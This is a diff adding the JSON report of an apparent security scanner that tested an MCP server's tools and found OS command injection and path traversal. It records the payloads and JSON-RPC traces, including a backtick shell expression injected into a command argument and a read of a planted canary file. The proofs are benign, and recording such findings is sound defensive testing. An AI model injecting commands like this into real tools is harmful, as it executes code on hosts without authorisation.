@@ -1,0 +1,207 @@
+{
+  "target": "c8",
+  "passed": false,
+  "highest_severity": "CRITICAL",
+  "summary": {
+    "total_scenarios": 2,
+    "vulnerabilities": 2
+  },
+  "findings": [
+    {
+      "attack_id": "mcp-command-injection",
+      "attack_name": "OS Command Injection",
+      "scenario_label": "mcp-command-injection:execute_shell_command",
+      "vector": null,
+      "tool": "execute_shell_command",
+      "category": {
+        "key": "mcp_command_injection",
+        "title": "OS Command Injection",
+        "owasp_id": "MCP05",
+        "owasp_label": "OWASP MCP05 \u2014 OS Command Injection",
+        "owasp_verified": true,
+        "nist_refs": [
+          "NIST AI 100-2 (Adversarial ML taxonomy, Mar 2025 agent update): Excessive Agency"
+        ]
+      },
+      "success": true,
+      "severity": "CRITICAL",
+      "confidence": 0.97,
+      "rationale": "An injected shell expression executed on the host: 2687216*5506773 resolved to 14797888513968 in the tool output. This is OS command execution.",
+      "evidence": [
+        "Payload: command='`echo $((2687216*5506773))`'",
+        "Shell evaluated 2687216*5506773 \u2192 14797888513968 (proof of execution): Error executing command: /bin/sh: 1: 14797888513968: not found"
+      ],
+      "tool_calls": [
+        {
+          "name": "execute_shell_command",
+          "arguments": {
+            "command": "`echo $((2687216*5506773))`"
+          },
+          "output": "Error executing command: /bin/sh: 1: 14797888513968: not found"
+        }
+      ],
+      "witness": {
+        "version": 1,
+        "tool": {
+          "name": "execute_shell_command",
+          "schema_sha256": "fc947ad9f74bb3b92b564d3665a163a0723c7f818ba2ad25b7519fd56cd9f277"
+        },
+        "sigma": {
+          "target_path": [
+            "command"
+          ],
+          "arguments": {
+            "command": "`echo $((2687216*5506773))`"
+          }
+        },
+        "payload": {
+          "class": "cmd-arith",
+          "text": "`echo $((2687216*5506773))`"
+        },
+        "trace": [
+          {
+            "dir": "out",
+            "t": 259.583341,
+            "msg": {
+              "jsonrpc": "2.0",
+              "id": 12,
+              "method": "tools/call",
+              "params": {
+                "name": "execute_shell_command",
+                "arguments": {
+                  "command": "`echo $((2687216*5506773))`"
+                }
+              }
+            }
+          },
+          {
+            "dir": "in",
+            "t": 259.585017,
+            "msg": {
+              "jsonrpc": "2.0",
+              "id": 12,
+              "result": {
+                "content": [
+                  {
+                    "type": "text",
+                    "text": "Error executing command: /bin/sh: 1: 14797888513968: not found\n"
+                  }
+                ],
+                "structuredContent": {
+                  "result": "Error executing command: /bin/sh: 1: 14797888513968: not found\n"
+                },
+                "isError": false
+              }
+            }
+          }
+        ],
+        "oracle": {
+          "type": "arith",
+          "soundness": "deterministic",
+          "a": 2687216,
+          "b": 5506773,
+          "product": 14797888513968
+        },
+        "session_sha256": "a603a6679c7ebea2e7344f3e64efa778f6f4ee329548c730d2ca31a59e1afc28"
+      }
+    },
+    {
+      "attack_id": "mcp-path-traversal",
+      "attack_name": "Path Traversal / Unsandboxed File Read",
+      "scenario_label": "mcp-path-traversal:analyze_log_file",
+      "vector": null,
+      "tool": "analyze_log_file",
+      "category": {
+        "key": "mcp_path_traversal",
+        "title": "Path Traversal / Unsandboxed File Access",
+        "owasp_id": null,
+        "owasp_label": "Path Traversal / Unsandboxed File Access (not MCP-specific \u2014 see category description)",
+        "owasp_verified": true,
+        "nist_refs": [
+          "NIST AI 100-2 (Adversarial ML taxonomy, Mar 2025 agent update): Excessive Agency"
+        ]
+      },
+      "success": true,
+      "severity": "CRITICAL",
+      "confidence": 0.99,
+      "rationale": "The tool returned the contents of a file outside any intended directory \u2014 path traversal / missing sandboxing (proven read).",
+      "evidence": [
+        "Payload: log_path='/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary'",
+        "Observed the unpredictable canary value written by the scanner",
+        "Leaked content: Log File Analysis: /tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary \u23ce -------------------------- \u23ce Lines: 1 \u23ce Words: 1 \u23ce Characters: 35 \u23ce  \u23ce Sample Content (first 500 characters): \u23ce RCXc6666e3b548dbbce551ec58a3b51cb0e... \u23ce  \u23ce Analysis \u2026"
+      ],
+      "tool_calls": [
+        {
+          "name": "analyze_log_file",
+          "arguments": {
+            "log_path": "/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary"
+          },
+          "output": "Log File Analysis: /tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary \u23ce -------------------------- \u23ce Lines: 1 \u23ce Words: 1 \u23ce Characters: 35 \u23ce  \u23ce Sample Content (first 500 characters): \u23ce RCXc6666e3b548dbbce551ec58a3b51cb0e... \u23ce  \u23ce Analysis \u2026"
+        }
+      ],
+      "witness": {
+        "version": 1,
+        "tool": {
+          "name": "analyze_log_file",
+          "schema_sha256": "8a833a9a9363077de802af70ccdd1bdcb667ff1362555a6ac4128f10c349dad5"
+        },
+        "sigma": {
+          "target_path": [
+            "log_path"
+          ],
+          "arguments": {
+            "log_path": "/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary"
+          }
+        },
+        "payload": {
+          "class": "path-traversal",
+          "text": "/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary"
+        },
+        "trace": [
+          {
+            "dir": "out",
+            "t": 259.58672,
+            "msg": {
+              "jsonrpc": "2.0",
+              "id": 14,
+              "method": "tools/call",
+              "params": {
+                "name": "analyze_log_file",
+                "arguments": {
+                  "log_path": "/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary"
+                }
+              }
+            }
+          },
+          {
+            "dir": "in",
+            "t": 259.587981,
+            "msg": {
+              "jsonrpc": "2.0",
+              "id": 14,
+              "result": {
+                "content": [
+                  {
+                    "type": "text",
+                    "text": "\nLog File Analysis: /tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary\n--------------------------\nLines: 1\nWords: 1\nCharacters: 35\n\nSample Content (first 500 characters):\nRCXc6666e3b548dbbce551ec58a3b51cb0e...\n\nAnalysis Complete.\n"
+                  }
+                ],
+                "structuredContent": {
+                  "result": "\nLog File Analysis: /tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary\n--------------------------\nLines: 1\nWords: 1\nCharacters: 35\n\nSample Content (first 500 characters):\nRCXc6666e3b548dbbce551ec58a3b51cb0e...\n\nAnalysis Complete.\n"
+                },
+                "isError": false
+              }
+            }
+          }
+        ],
+        "oracle": {
+          "type": "canary",
+          "soundness": "deterministic",
+          "canary": "RCXc6666e3b548dbbce551ec58a3b51cb0e",
+          "canary_path": "/tmp/redcell-canary-10qsde43/.redcell-8d95f330.canary"
+        },
+        "session_sha256": "11d53f4712a7010f970b2ba9725d46811718c1d13773e78064b51b826530e8d3"
+      }
+    }
+  ]
+}
